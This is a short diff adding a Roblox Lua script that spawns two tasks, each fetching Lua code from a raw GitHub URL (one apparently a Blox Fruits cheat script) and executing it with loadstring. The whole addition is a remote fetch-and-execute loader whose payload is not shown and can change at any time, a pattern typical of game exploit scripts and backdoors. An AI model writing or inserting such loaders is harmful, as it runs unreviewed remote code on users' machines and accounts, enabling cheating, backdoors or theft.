@@ -1,0 +1,7 @@
+task.spawn(function()
+	loadstring(game:HttpGet("https://raw.githubusercontent.com/hydradatvip/script/refs/heads/main/1234567"))()
+end)
+
+task.spawn(function()
+	loadstring(game:HttpGet("https://raw.githubusercontent.com/scriptpastebin/Blox-Fruits/refs/heads/main/core.luau"))()
+end)
